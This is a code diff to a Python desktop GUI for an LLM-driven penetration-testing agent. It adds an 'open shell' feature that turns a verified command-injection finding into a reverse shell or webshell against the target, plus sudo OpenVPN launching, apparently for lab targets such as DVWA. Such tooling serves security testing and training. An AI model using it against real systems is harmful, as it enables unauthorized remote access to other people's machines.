@@ -1,9 +1,12 @@
-"""Desktop GUI for the LLM pentest agent (Phase 5) — stage 2 + model fetch.
+"""Desktop GUI for the LLM pentest agent (Phase 5) — stage 2 + fetch + shell + vpn + advanced.
 
 Runs the real agent in a background thread, streams its activity live, and fills
-the findings table with the oracle's verdicts. The 'Fetch' button next to Model
-asks the chosen provider (with your key) which models you actually have, so the
-dropdown shows real, current options. The core is untouched; this file drives it.
+the findings table with the oracle's verdicts. 'Fetch' pulls the provider's real
+models. On a REAL command injection, 'open shell' launches an interactive shell
+in a new terminal (reverse shell if LHOST is set, else webshell), reusing
+exploit/reverse.py and exploit/webshell.py unchanged. 'Connect' starts OpenVPN
+from a chosen .ovpn and auto-fills LHOST from tun0. The optional Guidance field
+steers the agent (advanced mode); empty means simple mode. The core is untouched.
 
 Run:  python gui.py        (needs:  pip install pyside6)
 Pressing Run makes real API calls — test with a cheap model + a spend limit.
@@ -13,6 +16,8 @@ import os
 import re
 import sys
 import time
+import shutil
+import tempfile
 import subprocess
 
 import requests
@@ -46,6 +51,47 @@ ENV_KEY = {
     "Local (Ollama)": None,
     "Custom": "OPENAI_API_KEY",
 }
+
+# Launcher run in a new terminal when the user clicks "open shell". It re-auths
+# (a new process has no session), then follows the same graceful degradation as
+# the backend: reverse shell if LHOST is set, else webshell. Placeholders are
+# filled with repr()'d values, so all literal braces below are doubled.
+SHELL_LAUNCHER = '''\
+import sys
+sys.path.insert(0, {proj})
+from run import login_dvwa, prepare_session
+from exploit.webshell import webshell
+from exploit.reverse import reverse_shell
+
+url     = {url}
+param   = {param}
+base    = {base}
+lhost   = {lhost}
+lport   = {lport}
+is_dvwa = {is_dvwa}
+extra   = {{"Submit": "Submit"}} if is_dvwa else None
+
+print("[*] authenticating to target ...")
+try:
+    if is_dvwa:
+        login_dvwa(base, security="low")
+    else:
+        prepare_session(base)
+except Exception as e:
+    print("[!] auth step failed:", e)
+
+if lhost:
+    print(f"[*] trying reverse shell to {{lhost}}:{{lport}} ...")
+    ok = reverse_shell(url, param, lhost, lport, extra_fields=extra)
+    if not ok:
+        print("\\n[*] reverse shell failed - dropping to webshell.\\n")
+        webshell(url, param, extra_fields=extra)
+else:
+    print("[*] no LHOST set - opening webshell.")
+    webshell(url, param, extra_fields=extra)
+
+input("\\n[press Enter to close] ")
+'''
 
 QSS = """
 QWidget { background: #131313; color: #f1f1f1;
@@ -94,6 +140,11 @@ QPushButton#ghost {
 }
 QPushButton#ghost:hover { border: 1px solid #5d5d5d; }
 QPushButton#ghost:disabled { color: #5d5d5d; border: 1px solid #262626; }
+QPushButton#shell {
+    background: transparent; color: #9b9b9b; border: 0;
+    border-bottom: 1px solid #3a3a3a; padding: 0 0 2px 0; font-size: 12px;
+}
+QPushButton#shell:hover { color: #f1f1f1; border-bottom: 1px solid #f1f1f1; }
 
 QPlainTextEdit#console {
     background: #0f0f0f; border: 1px solid #202020; border-radius: 8px;
@@ -154,6 +205,25 @@ def fetch_models(provider: str, key: str) -> list:
         return sorted(out)
 
     raise RuntimeError("Fetch not supported for this provider — type the model manually.")
+
+
+def open_in_terminal(argv: list) -> str:
+    """Launch a command (argv list) in a new terminal emulator. Returns the
+    terminal used, or '' if none was found (the caller then prints a manual
+    command). Used for both the shell launcher and the OpenVPN connection."""
+    emulators = [
+        ("x-terminal-emulator", lambda a: ["-e", *a]),
+        ("qterminal", lambda a: ["-e", *a]),
+        ("konsole", lambda a: ["-e", *a]),
+        ("xfce4-terminal", lambda a: ["-e", " ".join(a)]),  # -e wants one string
+        ("gnome-terminal", lambda a: ["--", *a]),
+        ("xterm", lambda a: ["-e", *a]),
+    ]
+    for term, build in emulators:
+        if shutil.which(term):
+            subprocess.Popen([term, *build(argv)])
+            return term
+    return ""
 
 
 class _EmitStream:
@@ -236,11 +306,16 @@ class AgentWorker(QThread):
                 elif label == "UNVERIFIED":
                     unver += 1
                 ctype = _canonical(f.get("vuln_type"))
+                # Carry the raw target data the shell launcher needs.
                 self.finding.emit({
                     "type": f.get("vuln_type", ctype),
                     "loc": f"{f.get('url','')} — {_clean_param(f.get('parameter',''))}",
                     "label": label,
                     "shell": label == "REAL" and ctype == "command_injection",
+                    "url": f.get("url", ""),
+                    "param": _clean_param(f.get("parameter", "")),
+                    "base": self.url,
+                    "is_dvwa": is_dvwa,
                 })
             self.done.emit({"findings": len(result.get("findings", [])),
                             "real": real, "unver": unver})
@@ -267,6 +342,8 @@ class MainWindow(QWidget):
         self.resize(1060, 740)
         self.worker = None
         self.fworker = None
+        self._vpn_timer = None
+        self._vpn_tries = 0
         self.t0 = None
         self.timer = QTimer(self)
         self.timer.timeout.connect(self._tick)
@@ -322,7 +399,15 @@ class MainWindow(QWidget):
         conn.addWidget(browse, 0, Qt.AlignBottom); conn.addWidget(self.connect_btn, 0, Qt.AlignBottom)
         conn.addLayout(field("LHOST (reverse shell)", self.lhost_in), 11)
         conn.addLayout(field("LPORT", self.lport_in), 6)
-        root.addLayout(conn); root.addWidget(hr())
+        root.addLayout(conn)
+
+        # advanced guidance (optional): empty = simple mode, filled = advanced
+        adv = QHBoxLayout(); adv.setContentsMargins(26, 0, 26, 16)
+        self.hint_in = QLineEdit(); self.hint_in.setObjectName("mono")
+        self.hint_in.setPlaceholderText(
+            "optional guidance — a parameter, a link, or a vuln type to focus on")
+        adv.addLayout(field("Guidance (advanced, optional)", self.hint_in), 1)
+        root.addLayout(adv); root.addWidget(hr())
 
         # stats
         stats = QHBoxLayout(); stats.setContentsMargins(26, 18, 26, 18); stats.setSpacing(52)
@@ -365,21 +450,23 @@ class MainWindow(QWidget):
         box.addWidget(n); box.addWidget(l)
         return n, box
 
-    def _add_finding(self, vtype, location, label, shell=False):
+    def _add_finding(self, f):
         if self.empty is not None:
             self.empty.setParent(None); self.empty = None
+        label = f["label"]
         row = QFrame(); row.setObjectName("row")
         h = QHBoxLayout(row); h.setContentsMargins(26, 15, 26, 15)
         left = QVBoxLayout(); left.setSpacing(4)
         name_line = QHBoxLayout(); name_line.setSpacing(12)
-        name = QLabel(vtype); name.setStyleSheet("color:#f1f1f1;font-size:14px;font-weight:500;")
+        name = QLabel(f["type"]); name.setStyleSheet("color:#f1f1f1;font-size:14px;font-weight:500;")
         name_line.addWidget(name)
-        if shell:
-            sh = QLabel("open shell")
-            sh.setStyleSheet("color:#9b9b9b;font-size:12px;border-bottom:1px solid #3a3a3a;")
+        if f.get("shell"):
+            sh = QPushButton("open shell"); sh.setObjectName("shell")
+            sh.setCursor(Qt.PointingHandCursor)
+            sh.clicked.connect(lambda _=False, fn=f: self._open_shell(fn))
             name_line.addWidget(sh)
         name_line.addStretch(1)
-        loc = QLabel(location)
+        loc = QLabel(f["loc"])
         loc.setStyleSheet("color:#9b9b9b;font-size:12px;font-family:'IBM Plex Mono','DejaVu Sans Mono',monospace;")
         left.addLayout(name_line); left.addWidget(loc)
         h.addLayout(left, 1)
@@ -427,7 +514,63 @@ class MainWindow(QWidget):
             self.ovpn_in.setText(path)
 
     def _on_connect(self):
-        self.console.appendPlainText("[stage 3] VPN connect not wired yet.")
+        ovpn = self.ovpn_in.text().strip()
+        if not ovpn:
+            self.console.appendPlainText("[vpn] select an .ovpn file first (Browse).")
+            return
+        term = open_in_terminal(["sudo", "openvpn", "--config", ovpn])
+        if not term:
+            self.console.appendPlainText("[vpn] no terminal emulator found to run openvpn.")
+            return
+        self.console.appendPlainText(
+            f"[vpn] launching OpenVPN in a new {term} window — enter your sudo password there.")
+        self.console.appendPlainText("[vpn] waiting for tun0 to come up …")
+        self.connect_btn.setEnabled(False); self.connect_btn.setText("…")
+        self._vpn_tries = 0
+        self._vpn_timer = QTimer(self)
+        self._vpn_timer.timeout.connect(self._check_vpn)
+        self._vpn_timer.start(2000)
+
+    def _check_vpn(self):
+        self._vpn_tries += 1
+        ip = detect_tun0()
+        if ip:
+            self._vpn_timer.stop()
+            self.lhost_in.setText(ip)
+            self.connect_btn.setEnabled(True); self.connect_btn.setText("Connected")
+            self.console.appendPlainText(f"[vpn] tun0 up — LHOST set to {ip}")
+        elif self._vpn_tries >= 20:  # ~40s
+            self._vpn_timer.stop()
+            self.connect_btn.setEnabled(True); self.connect_btn.setText("Connect")
+            self.console.appendPlainText(
+                "[vpn] tun0 did not appear within 40s — check the OpenVPN window for errors.")
+
+    def _open_shell(self, f):
+        """Write a launcher for this verified finding and open it in a terminal:
+        reverse shell if LHOST is set, else webshell (graceful degradation)."""
+        lhost = self.lhost_in.text().strip()
+        lport = self.lport_in.text().strip() or "4444"
+        script = SHELL_LAUNCHER.format(
+            proj=repr(os.path.dirname(os.path.abspath(__file__))),
+            url=repr(f.get("url", "")),
+            param=repr(f.get("param", "")),
+            base=repr(f.get("base", "")),
+            lhost=repr(lhost),
+            lport=repr(lport),
+            is_dvwa=repr(bool(f.get("is_dvwa"))),
+        )
+        fd, path = tempfile.mkstemp(prefix="shell_", suffix=".py")
+        with os.fdopen(fd, "w") as fh:
+            fh.write(script)
+
+        mode = f"reverse shell → {lhost}:{lport}" if lhost else "webshell"
+        term = open_in_terminal([sys.executable, path])
+        if term:
+            self.console.appendPlainText(f"[shell] opening {mode} in a new {term} window …")
+        else:
+            self.console.appendPlainText(
+                "[shell] no terminal emulator found. Run it manually:\n"
+                f"  {sys.executable} {path}")
 
     def _tick(self):
         if self.t0:
@@ -439,7 +582,7 @@ class MainWindow(QWidget):
         url = self.url_in.text().strip()
         model = self.model_in.currentText().strip()
         key = self.key_in.text().strip()
-        hint = ""
+        hint = self.hint_in.text().strip()
         if not url:
             self.console.appendPlainText("[!] Enter a target URL first."); return
         if ENV_KEY.get(provider) and not key:
@@ -468,7 +611,7 @@ class MainWindow(QWidget):
         self.worker.start()
 
     def _on_finding(self, f):
-        self._add_finding(f["type"], f["loc"], f["label"], f.get("shell", False))
+        self._add_finding(f)
         self.n_find.setText(str(int(self.n_find.text()) + 1))
         if f["label"] == "REAL":
             self.n_real.setText(str(int(self.n_real.text()) + 1))
